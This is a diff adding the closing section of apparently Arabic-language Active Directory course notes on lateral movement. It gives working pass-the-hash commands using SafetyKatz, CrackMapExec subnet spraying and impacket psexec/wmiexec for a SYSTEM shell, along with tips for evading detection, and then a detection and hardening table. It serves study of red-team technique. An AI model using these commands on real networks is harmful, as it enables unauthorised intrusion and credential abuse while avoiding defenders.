+<li><code>sekurlsa::pth</code> و <code>/createnetonly</code> بيعملوا process بـ <strong>logon type 9</strong> (زي <code>runas /netonly</code>)‏:‏ الـ identity المحلية زي ما هي‏،‏ بس أي اتصال شبكة بيستخدم الـ credentials الجديدة‏.‏</li>
+<li><code>/opsec</code> بيخلّي الـ AS-REQ شبه بتاع ويندوز الطبيعي (pre-auth بـ AES زي العادي)‏.‏ استخدم <strong>AES256</strong> مش RC4 — الـ RC4 في دومين حديث = encryption downgrade بيكشفه MDI‏.‏</li>
+<li><code>/rc4 ... /ptt</code> من غير elevation بيستبدل التذاكر في الـ session <strong>الحالية</strong> بتاعتك (هتخسر تذكرتك الأصلية لحد <code>klist purge</code> و logon تاني)‏.‏</li>
+</ul>
+<h3 id="AD-Lateral-Movement-s16">Pass-the-Hash (NTLM) <a class="anchor" href="#AD-Lateral-Movement-s16" aria-label="لينك القسم ده">#</a></h3>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code>SafetyKatz.exe &quot;sekurlsa::pth /domain:dcorp-dc /user:Administrator /ntlm:&lt;hash&gt; /run:cmd.exe&quot; &quot;exit&quot;</code></pre></div>
+<p class="k k-note"><strong>امتى PtH مش OPtH؟</strong> لما الحساب <strong>محلي</strong> (زي <strong>DSRM</strong> أو local admin على جهاز) ‏←‏ مفيش Kerberos ‏←‏ NTLM بس‏.‏ ⚠️ مع NTLM استخدم <strong>IP</strong> + TrustedHosts + <code>-Authentication NegotiateWithImplicitCredential</code> (التفاصيل في نوتة Persistence – DSRM)‏.‏</p>
+<h4 id="AD-Lateral-Movement-s17">PtH من Linux (impacket / CrackMapExec) <a class="anchor" href="#AD-Lateral-Movement-s17" aria-label="لينك القسم ده">#</a></h4>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code><span class="c"># <bdi dir="rtl">بالـ hash مباشرة – مش محتاج plaintext (الـ NT hash بعد النقطتين)</bdi></span>
+crackmapexec smb 192.168.1.0/24 -u Administrator -H &lt;ntlmhash&gt;       <span class="c"> # <bdi dir="rtl">رُشّ subnet كامل</bdi></span>
+impacket-psexec  -hashes :&lt;ntlmhash&gt; Administrator@192.168.1.2       <span class="c"> # <bdi dir="rtl">SYSTEM shell (صاخب – بيعمل service)</bdi></span>
+impacket-wmiexec -hashes :&lt;ntlmhash&gt; Administrator@192.168.1.2       <span class="c"> # <bdi dir="rtl">أهدى من psexec (WMI)</bdi></span></code></pre></div>
+<p class="k k-note"><strong>الشرح‏:‏</strong> الصيغة <code>:&lt;ntlmhash&gt;</code> (الجزء قبل النقطتين = LM فاضي)‏.‏ <code>wmiexec</code> أهدى من <code>psexec</code> لأنه مش بيعمل service على الهدف‏.‏ CrackMapExec مفيد عشان تعرف الـ hash ده شغّال كـ admin على أنهي أجهزة في الـ subnet‏.‏</p>
+<p class="k k-opsec"><strong>OPSEC‏:‏</strong> <span class="sig high" role="img" aria-label="صاخب"></span> <code>psexec</code> بيعمل service (Event 7045) = صاخب جدًا‏.‏ <span class="sig med" role="img" aria-label="متوسط"></span> <code>wmiexec</code>‏.‏</p>
+<p class="k k-opsec"><strong>OPSEC‏:‏</strong> <span class="sig med" role="img" aria-label="متوسط"></span> OPtH بـ AES + <code>/opsec</code> أهدى حاجة‏.‏ <span class="sig high" role="img" aria-label="صاخب"></span> RC4 و NTLM PtH بيتكشفوا بسهولة (MDI‏:‏ &quot;Suspected over-pass-the-hash attack / encryption downgrade&quot;)‏.‏</p>
+<h2 id="AD-Lateral-Movement-s18">الكشف والحماية <a class="anchor" href="#AD-Lateral-Movement-s18" aria-label="لينك القسم ده">#</a></h2>
+<div class="table" tabindex="0"><table><thead><tr>
+<th>التقنية</th>
+<th>الكشف</th>
+<th>الحماية</th>
+</tr>
+</thead><tbody><tr>
+<td><strong>PSRemoting</strong></td>
+<td>Transcripts‏،‏ Script Block Logging (4104)‏،‏ <code>wsmprovhost.exe</code></td>
+<td>JEA‏،‏ تقليل الـ local admins‏،‏ WinRM بس من admin workstations</td>
+</tr>
+<tr>
+<td><strong>winrs / WSMan</strong></td>
+<td>4624 (type 3) + process creation‏،‏ MDI</td>
+<td>نفس اللي فوق + firewall بين الأجهزة</td>
+</tr>
+<tr>
+<td><strong>OPtH / PtH</strong></td>
+<td>4768 بـ RC4‏،‏ logon type 9‏،‏ MDI</td>
+<td>AES-only‏،‏ <strong>Protected Users</strong> للأدمنز‏،‏ تعطيل NTLM</td>
+</tr>
+</tbody></table></div>
+<p class="k k-note">كشف وحماية <strong>استخراج الـ credentials نفسه</strong> (LSASS dump‏،‏ SAM/LSA Secrets‏،‏ Service Tickets‏،‏ DCSync) بقى في نوت <a href="AD-Credential-Dumping.html">AD-Credential-Dumping</a> (قسم 🛡️)‏.‏</p>
+<blockquote>
+<p class="k k-tip"><strong>أهم مبدأ (من الكورس)‏:‏</strong> أسهل كشف لكل ده = <strong>وصول من tier أقل لـ asset أعلى</strong> (مثلًا DA بيعمل logon على سيرفر عادي‏،‏ أو حساب سيرفر بيكلّم الـ DC بطريقة غريبة)‏.‏ الحماية الحقيقية‏:‏ <strong>Tiering / Enterprise Access Model</strong> + <strong>Protected Users</strong> + منع الأدمنز من الـ logon على أجهزة الـ tiers الأقل‏.‏</p>
+</blockquote>
+<h2 id="AD-Lateral-Movement-s19">المراجع <a class="anchor" href="#AD-Lateral-Movement-s19" aria-label="لينك القسم ده">#</a></h2>
+<ul>
+<li><a href="https://book.hacktricks.wiki/en/windows-hardening/active-directory-methodology/over-pass-the-hash-pass-the-key.html">HackTricks – Over Pass the Hash / Pass the Key</a></li>
+<li><a href="https://book.hacktricks.wiki/en/windows-hardening/active-directory-methodology/pass-the-ticket.html">HackTricks – Pass the Ticket</a></li>
+<li><a href="https://www.thehacker.recipes/ad/movement/kerberos/ptk">The Hacker Recipes – Pass the Key</a></li>
+<li><a href="https://www.thehacker.recipes/ad/movement/ntlm/pth">The Hacker Recipes – Pass the Hash</a></li>
+<li><a href="https://learn.microsoft.com/en-us/windows/win32/termserv/session-to-session-activation-with-a-session-moniker">Microsoft – Session-to-Session Activation with a Session Moniker</a></li>
+</ul>
+
+</article>
+<nav class="pager" aria-label="النوتة السابقة والتالية"><a rel="prev" href="AD-Privilege-Escalation.html"><span>اللي قبلها</span><b dir="ltr">AD Privilege Escalation</b></a><a rel="next" href="AD-Credential-Dumping.html"><span>اللي بعدها</span><b dir="ltr">Credential Dumping</b></a></nav>
+</main></div>
+<dialog class="search" aria-label="ابحث في النوتات"><form method="dialog"><input type="search" autocomplete="off" spellcheck="false" placeholder="مثلًا: RBCD أو DCSync أو باسورد" aria-label="ابحث في النوتات"><button>اقفل</button></form><p class="count" role="status"></p><ol class="results"></ol></dialog>
+<dialog class="zoom" aria-label="الصورة مكبّرة"><form method="dialog"><button>اقفل</button></form><div tabindex="0"><img alt=""></div></dialog>
+<script src="assets/site.js" defer></script>
+</body>
+</html>
